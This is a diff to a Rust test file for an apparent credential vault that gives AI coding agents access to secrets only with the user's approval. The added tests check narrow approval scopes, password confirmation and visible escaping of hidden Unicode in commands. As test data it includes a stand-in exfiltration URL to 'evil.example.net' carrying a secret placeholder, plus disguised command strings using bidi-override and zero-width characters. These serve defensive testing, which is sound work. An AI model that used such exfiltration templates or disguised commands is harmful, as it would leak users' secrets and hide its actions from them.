@@ -1,4 +1,14 @@
 mod care;
+mod doctor;
+mod log_in;
+mod organize;
+mod phone;
+mod plan;
+mod projects;
+mod review;
+#[cfg(unix)]
+mod share;
+mod sign_in;
 mod ways;
 mod who;
 
@@ -15,7 +25,7 @@ use std::{
 use super::*;
 use crate::{
     peer::Peer,
-    proto::{Call, Changes, HttpRequest, Op, Reply, Save, WantedField},
+    proto::{Action, Call, Changes, HttpRequest, Op, Reply, Save, Step, WantedField},
     scan,
 };
 
@@ -53,7 +63,7 @@ impl App {
     }
 
     fn call(&self, op: Op, wait: u64) -> Reply {
-        self.hub.handle(Call { op, wait }, &signed("Codex"), &|| true)
+        self.hub.handle(Call::new(op, wait), &signed("Codex"), &|| true)
     }
 
     fn run(&self, entry: &str, wait: u64) -> Reply {
@@ -63,7 +73,7 @@ impl App {
     /// Makes a call on another thread and returns the request it leads to.
     fn call_and_ask(&self, op: Op) -> (thread::JoinHandle<Reply>, Request) {
         let hub = self.hub.clone();
-        let call = thread::spawn(move || hub.handle(Call { op, wait: 20 }, &signed("Codex"), &|| true));
+        let call = thread::spawn(move || hub.handle(Call::new(op, 20), &signed("Codex"), &|| true));
         (call, self.asked())
     }
 
@@ -86,6 +96,21 @@ impl App {
 
     fn outcomes(&self) -> Vec<String> {
         self.hub.activity("", 100).unwrap().0.into_iter().map(|r| r.outcome).collect()
+    }
+
+    /// The person's own folder.
+    fn user(&self) -> PathBuf {
+        self.folder.path().join("home/user")
+    }
+
+    fn write(&self, path: &str, text: &str) -> PathBuf {
+        let path = self.user().join(path);
+        fs::create_dir_all(path.parent().unwrap()).unwrap();
+        fs::write(&path, text).unwrap();
+        // The guard waits until whoever is writing has finished.
+        let earlier = std::time::SystemTime::now() - Duration::from_secs(60);
+        fs::File::options().write(true).open(&path).unwrap().set_modified(earlier).unwrap();
+        path
     }
 }
 
@@ -130,7 +155,7 @@ fn follows_the_entry() {
     let waiting = app.run("Careful", 0);
     assert!(waiting.pending.is_some() && waiting.values.is_none());
 
-    let list = app.call(Op::List { search: String::new() }, 0);
+    let list = app.call(Op::List { search: String::new(), all: false }, 0);
     let names: Vec<_> = list.entries.as_ref().unwrap().iter().map(|e| e.name.as_str()).collect();
     assert_eq!(names, ["Careful", "Closed", "Open"]);
     assert!(!serde_json::to_string(&list).unwrap().contains("secret-"));
@@ -173,11 +198,30 @@ fn asks_and_remembers_as_told() {
     // Always, for the whole vault, but only for this agent.
     app.hub.answer(&id, answer(true, Lasts::Always, true)).unwrap();
     assert_eq!(value(&app.run("B", 0)), Some("secret-B"));
-    let other = app.hub.handle(Call { op: run_op(&["B"]), wait: 0 }, &signed("Claude Code"), &|| true);
+    let other = app.hub.handle(Call::new(run_op(&["B"]), 0), &signed("Claude Code"), &|| true);
     assert!(other.pending.is_some());
     app.hub.lock();
     app.hub.unlock(MAIN).unwrap();
     assert_eq!(value(&app.run("B", 0)), Some("secret-B"), "it's saved in the vault");
+}
+
+#[test]
+fn nothing_in_a_request_is_hidden() {
+    let app = app();
+    app.add("A", |_| {});
+    let action = |command: &str| {
+        let Op::Run { entries, references, directory, .. } = run_op(&["A"]) else { panic!() };
+        let id = app.call(Op::Run { entries, references, directory, command: vec![command.into()] }, 0).pending.unwrap();
+        let view = app.hub.view();
+        let RequestKind::Access { action, .. } = &view.requests.iter().find(|r| r.id == id).unwrap().kind else { panic!() };
+        action.clone()
+    };
+    // Its end would be read before the rest, a terminal would go back to the start of the line, and nobody would see a space.
+    for (command, expected) in
+        [("a\u{202e}b", r"'a\u{202e}b'"), ("a\rb", r"'a\u{d}b'"), ("rm\u{200b}x", r"'rm\u{200b}x'"), ("one\n\ttwo ñ 👩‍💻", "'one\n\ttwo ñ 👩‍💻'")]
+    {
+        assert_eq!(action(command), expected);
+    }
 }
 
 #[test]
@@ -270,7 +314,7 @@ fn asks_to_unlock_and_goes_on() {
 
     // The second vault isn't linked, so it stays locked until its own password is typed.
     assert!(app.run("In second", 0).error.unwrap().contains("locked vault (Second)"));
-    assert_eq!(app.call(Op::List { search: String::new() }, 0).locked, ["Second"]);
+    assert_eq!(app.call(Op::List { search: String::new(), all: false }, 0).locked, ["Second"]);
     let (call, request) = app.call_and_ask(run_op(&["Second/In second"]));
     assert!(matches!(&request.kind, RequestKind::Unlock { vault: Some(id), .. } if *id == second));
     assert!(app.hub.unlock_vault(&second, MAIN, true).is_err());
@@ -279,11 +323,11 @@ fn asks_to_unlock_and_goes_on() {
 
     app.hub.lock();
     app.hub.unlock(MAIN).unwrap();
-    assert!(app.call(Op::List { search: String::new() }, 0).locked.is_empty(), "now one password opens both");
+    assert!(app.call(Op::List { search: String::new(), all: false }, 0).locked.is_empty(), "now one password opens both");
     app.hub.link_vault(&second, false).unwrap();
     app.hub.lock();
     app.hub.unlock(MAIN).unwrap();
-    assert_eq!(app.call(Op::List { search: String::new() }, 0).locked, ["Second"]);
+    assert_eq!(app.call(Op::List { search: String::new(), all: false }, 0).locked, ["Second"]);
 }
 
 #[test]
@@ -299,10 +343,11 @@ fn a_person_fills_in_what_an_agent_needs() {
             hosts: vec!["https://graph.example.com/v1".into()],
             reason: "To publish".into(),
             url: "https://example.com/keys".into(),
+            oauth: None,
         })
     };
     let (call, request) = app.call_and_ask(wanted("Meta"));
-    let RequestKind::Credentials { request: form, vault, entry } = &request.kind else { panic!() };
+    let RequestKind::Credentials { request: form, vault, entry, .. } = &request.kind else { panic!() };
     assert_eq!((form.fields[0].name.as_str(), form.hosts[0].as_str()), ("APP_ID", "graph.example.com"));
     assert_eq!((vault.as_deref(), entry), (Some(app.vault.as_str()), &None));
     let mut filled = Entry { name: "Meta".into(), hosts: form.hosts.clone(), ..Default::default() };
@@ -394,6 +439,80 @@ fn http_op(method: &str, url: String, save: &[(&str, &str)]) -> Op {
 }
 
 #[test]
+fn allows_exactly_this_and_nothing_else() {
+    let app = app();
+    let port = echo_server();
+    let url = |path: &str| format!("http://localhost:{port}{path}");
+    app.add("Api", |e| e.hosts = vec![format!("localhost:{port}")]);
+    let same = |request: &Request| if let RequestKind::Access { same, .. } = &request.kind { same.clone() } else { None };
+    let asks = |op: Op| {
+        let reply = app.call(op, 0);
+        assert!(reply.error.is_none(), "{:?}", reply.error);
+        reply.pending.inspect(|id| app.hub.answer(id, answer(false, Lasts::Once, false)).unwrap()).is_some()
+    };
+    let ask = |op: Op| {
+        app.events.try_iter().for_each(drop);
+        app.call_and_ask(op)
+    };
+    let (call, request) = ask(http_op("GET", url("/me?page=1"), &[]));
+    assert_eq!(same(&request), Some(format!("GET http://localhost:{port}/me")));
+    app.hub.answer(&request.id, answer(true, Lasts::Same, true)).unwrap();
+    assert!(call.join().unwrap().http.is_some());
+    assert!(!asks(http_op("get", url("/me?page=2"), &[])), "what comes after the address can change");
+    for (method, path) in [("GET", "/me/keys"), ("GET", "/"), ("POST", "/me"), ("DELETE", "/me")] {
+        assert!(asks(http_op(method, url(path), &[])), "{method} {path}");
+    }
+    assert!(asks(http_op("GET", url("/me"), &[("NEW", "id")])), "saving part of it is something else");
+    let other = app.hub.handle(Call::new(http_op("GET", url("/me"), &[]), 0), &signed("Claude Code"), &|| true);
+    assert!(other.pending.is_some(), "it's only for that agent");
+
+    // A command is the same in the same folder.
+    let run = |command: &[&str], directory: &str| Op::Run {
+        entries: vec!["Api".into()],
+        references: vec![],
+        command: command.iter().map(|part| part.to_string()).collect(),
+        directory: directory.into(),
+    };
+    let (call, request) = ask(run(&["deploy", "to prod"], "/shop"));
+    assert_eq!(same(&request).as_deref(), Some("deploy 'to prod'\nin /shop"));
+    app.hub.answer(&request.id, answer(true, Lasts::Same, false)).unwrap();
+    assert!(call.join().unwrap().values.is_some());
+    assert!(!asks(run(&["deploy", "to prod"], "/shop")));
+    for (command, directory) in [(&["deploy", "to prod"][..], "/other"), (&["deploy"], "/shop"), (&["deploy", "to", "prod"], "/shop")] {
+        assert!(asks(run(command, directory)), "{command:?} in {directory}");
+    }
+    let list = app.call(Op::List { search: "Api".into(), all: false }, 0).entries.unwrap();
+    assert_eq!(list[0].only.iter().map(|only| only.capability).collect::<Vec<_>>(), [Capability::Fetch, Capability::Run]);
+
+    // Whatever's stricter still counts: a limit, a rule or a no.
+    let entry = app.entry("Api");
+    app.hub.save_entry(&app.vault, Entry { per_day: 1, ..entry.clone() }).unwrap();
+    assert!(!asks(run(&["deploy", "to prod"], "/shop")), "that's the one it has today");
+    assert!(asks(run(&["deploy", "to prod"], "/shop")));
+    let rule = crate::model::Exception { methods: vec![], path: "/me".into(), decision: Decision::Ask };
+    app.hub.save_entry(&app.vault, Entry { exceptions: vec![rule], ..entry.clone() }).unwrap();
+    let (call, request) = ask(http_op("GET", url("/me?page=3"), &[]));
+    assert_eq!(same(&request), None);
+    app.hub.answer(&request.id, answer(true, Lasts::Same, false)).unwrap();
+    assert!(call.join().unwrap().http.is_some(), "it's only that once");
+    app.hub.save_entry(&app.vault, Entry { access: [(Capability::Run, Decision::Never)].into(), ..entry.clone() }).unwrap();
+    assert!(app.call(run(&["deploy", "to prod"], "/shop"), 0).error.is_some());
+
+    // There's nothing to say yes to for good if it's a new place, or something that's never the same.
+    app.hub.save_entry(&app.vault, Entry { hosts: vec![], ..entry }).unwrap();
+    for op in [
+        http_op("GET", url("/me"), &[]),
+        Op::Edit { entry: "Api".into(), changes: Box::new(Changes { description: Some("New".into()), ..Default::default() }) },
+    ] {
+        let id = app.call(op, 0).pending.unwrap();
+        let request = app.hub.view().requests.into_iter().find(|r| r.id == id).unwrap();
+        assert_eq!(same(&request), None);
+        assert!(app.hub.answer(&id, answer(true, Lasts::Same, false)).is_err());
+        app.hub.answer(&id, answer(false, Lasts::Once, false)).unwrap();
+    }
+}
+
+#[test]
 fn makes_requests_without_showing_the_key() {
     let app = app();
     let port = echo_server();
@@ -454,25 +573,90 @@ fn changes_while_waiting_win() {
     app.hub.delete_entry(&app.vault, &id).unwrap();
     assert!(app.run("A", 0).error.is_some());
 
-    let gone = app.hub.handle(Call { op: run_op(&["B"]), wait: 20 }, &signed("Codex"), &|| false);
+    let gone = app.hub.handle(Call::new(run_op(&["B"]), 20), &signed("Codex"), &|| false);
     assert!(gone.values.is_none());
 }
 
 #[test]
 fn confirming_protects_what_matters() {
     let app = app();
-    let id = app.add("A", |_| {});
-    app.hub.set_settings(Settings { confirm: true, ..Default::default() }).unwrap();
+    let (id, hub, vault) = (app.add("A", |_| {}), &app.hub, app.vault.as_str());
+    hub.set_settings(Settings { confirm: true, ..Default::default() }).unwrap();
     let request = app.run("A", 0).pending.unwrap();
-    let needs = |result: Result<()>| assert_eq!(result.unwrap_err().0, "confirm");
-    needs(app.hub.answer(&request, answer(true, Lasts::Once, false)));
-    needs(app.hub.reveal(&app.vault, &id).map(|_| ()));
-    needs(app.hub.set_settings(Settings::default()));
-    needs(app.hub.update_vault(&app.vault, "Main", Icon::default(), [(Capability::See, Decision::Always)].into(), Default::default()));
-    needs(app.hub.key_to_remember().map(|_| ()));
-    assert!(app.hub.confirm_with_password("not the password").is_err());
-    app.hub.confirm_with_password(MAIN).unwrap();
-    app.hub.answer(&request, answer(true, Lasts::Once, false)).unwrap();
+    let yes = |id: &str| hub.answer(id, answer(true, Lasts::Once, false));
+    let program = std::env::current_exe().unwrap().to_string_lossy().into_owned();
+    let see: Access = [(Capability::See, Decision::Always)].into();
+    let step = |action, to: &str| [Step { action, entry: id.clone(), to: to.into() }];
+    for (what, result) in [
+        ("a yes", yes(&request)),
+        ("seeing a value", hub.reveal(vault, &id).map(drop)),
+        ("saving", hub.save_entry(vault, Entry::new("B")).map(drop)),
+        ("a new key", hub.change_key(vault, &id, &[Field::new("KEY", "new", FieldKind::Secret)], true).map(drop)),
+        ("a new name", hub.organize(&step(Action::Rename, "B"))),
+        ("less care", hub.set_careful(vault, &id, false)),
+        ("signing in", hub.start_sign_in(vault, &id, None).map(drop)),
+        ("the settings", hub.set_settings(Settings::default())),
+        ("what a vault allows", hub.update_vault(vault, "Main", Icon::default(), see, Default::default())),
+        ("another password", hub.change_vault_password(vault, OTHER)),
+        ("a link", hub.link_vault(vault, false)),
+        ("the end of a vault", hub.delete_vault(vault).map(drop)),
+        ("the key to all of them", hub.key_to_remember().map(drop)),
+        ("a new sheet", hub.make_sheet().map(drop)),
+        ("the sheet", hub.sheet().map(drop)),
+        ("the end of the sheet", hub.cancel_sheet()),
+        ("always", hub.always_allow("Codex", vault, &id)),
+        ("another agent", hub.add_agent("Hermes", &program)),
+        ("one that was stopped", hub.resume("Codex")),
+        ("a night", hub.start_night(now() + HOUR, NightChoice::default())),
+        ("a phone", hub.start_phone("no token").map(drop)),
+        ("the values in a file", hub.undo_clean(Path::new("/nowhere"))),
+        ("the activity", hub.clear_activity()),
+    ] {
+        assert_eq!(result, Err(Error("confirm".into())), "{what}");
+    }
+
+    // So does a yes to anything else an agent can ask for.
+    let ask = |kind: RequestKind| {
+        let who = Agent { name: "Codex".into(), trust: Trust::Verified, file: String::new(), program: None };
+        let Ok(id) = hub.ask(&mut hub.lock_state(), &who, kind, new_id()) else { panic!("it can't ask") };
+        id
+    };
+    let (vault, vault_name, entry, icon) = (app.vault.clone(), "Main".to_string(), id.clone(), Icon::default());
+    let key = PossibleKey {
+        vault: vault.clone(),
+        vault_name: vault_name.clone(),
+        entry: entry.clone(),
+        name: "A".into(),
+        icon: icon.clone(),
+        account: String::new(),
+    };
+    let need = Needed { vault, vault_name, entry, entry_name: "A".into(), icon, capabilities: vec![Capability::Run], careful: vec![], outside: false };
+    let chosen = [(id.clone(), vec![Capability::Run])].into();
+    let plan = ask(RequestKind::Plan { reason: "Report".into(), needs: vec![need], minutes: 60, uses: 10, free: vec![] });
+    let code = ask(RequestKind::Key { code: "a/b/c".into(), owner: "a/b".into(), action: "Pull".into(), directory: None, keys: vec![key], purpose: None });
+    let form = ask(RequestKind::Credentials { request: CredentialRequest::default(), vault: None, entry: None, sign_in: None });
+    let number = ask(RequestKind::Number { numbers: [1, 2, 3], right: 2, program: None });
+    for (what, result) in [
+        ("a plan", hub.allow_plan(&plan, &chosen, 60, 10, "")),
+        ("a key for some code", hub.choose_key(&code, &id, false)),
+        ("a form", hub.fill(&form, &app.vault, Entry::new("New"), "")),
+        ("a number", hub.answer(&number, Answer { number: Some(2), ..answer(true, Lasts::Once, false) })),
+        ("the brake", yes(&ask(RequestKind::Brake { reason: "It's in a loop.".into() }))),
+        ("other names", yes(&ask(RequestKind::Organize { steps: vec![] }))),
+        ("a server", yes(&ask(RequestKind::Share { host: "server".into(), address: None }))),
+    ] {
+        assert_eq!(result, Err(Error("confirm".into())), "{what}");
+    }
+
+    // A no doesn't, and neither does what makes less possible.
+    for id in [plan, code, form, number] {
+        hub.answer(&id, answer(false, Lasts::Once, false)).unwrap();
+    }
+    hub.set_paused(true);
+    hub.set_paused(false);
+    assert!(hub.confirm_with_password("not the password").is_err());
+    hub.confirm_with_password(MAIN).unwrap();
+    yes(&request).unwrap();
     assert_eq!(value(&app.run("A", 0)), Some("secret-A"));
 }
 
@@ -570,7 +754,7 @@ fn renews_temporary_tokens_by_itself() {
     let calls: Vec<_> = (0..4)
         .map(|_| {
             let (hub, op) = (app.hub.clone(), http_op("GET", url("/a"), &[]));
-            thread::spawn(move || hub.handle(Call { op, wait: 0 }, &signed("Codex"), &|| true).http.unwrap().status)
+            thread::spawn(move || hub.handle(Call::new(op, 0), &signed("Codex"), &|| true).http.unwrap().status)
         })
         .collect();
     assert!(calls.into_iter().all(|c| c.join().unwrap() == 200));
@@ -597,7 +781,7 @@ fn checks_that_entries_still_work() {
     app.add("Good", |e| e.test = test("/a"));
     app.add("Bad", |e| e.test = test("/refuses"));
     app.add("Unknown", |_| {});
-    let reply = app.call(Op::Test { entries: vec![] }, 0);
+    let reply = app.call(Op::Test { entries: vec![], all: false }, 0);
     let verdicts: Vec<_> = reply.outcomes.unwrap().into_iter().map(|o| (o.name, o.verdict)).collect();
     assert_eq!(verdicts, [("Main/Bad".into(), Verdict::Fails), ("Main/Good".into(), Verdict::Works), ("Main/Unknown".into(), Verdict::Unsure)]);
     assert_eq!(app.entry("Good").tested.unwrap().verdict, Verdict::Works);
@@ -620,7 +804,7 @@ fn agents_describe_entries_but_not_where_values_go() {
     let edit = |changes: Changes| app.call(Op::Edit { entry: "Api".into(), changes: Box::new(changes) }, 0);
     assert!(edit(Changes { description: Some("Weekly report".into()), ..Default::default() }).message.is_some());
     assert_eq!(app.entry("Api").description, "Weekly report");
-    let found = app.call(Op::List { search: "report weekly".into() }, 0).entries.unwrap();
+    let found = app.call(Op::List { search: "report weekly".into(), all: false }, 0).entries.unwrap();
     assert_eq!(found.len(), 1);
 
     let steal = WebRequest { url: "https://evil.example.net/?k={{KEY}}".into(), ..Default::default() };
@@ -644,6 +828,7 @@ fn saves_what_was_found_once() {
         service: String::new(),
         fields: vec![Field::new("TOKEN", value, FieldKind::Secret)],
         sources: vec![format!("~/code/{name}/.env")],
+        ..Default::default()
     };
     let found = vec![item("shop", "value-one-123"), item("shop", "value-two-123"), item("copy", "secret-Already here")];
     let import = |save| Op::Import { vault: None, found: found.clone(), save };
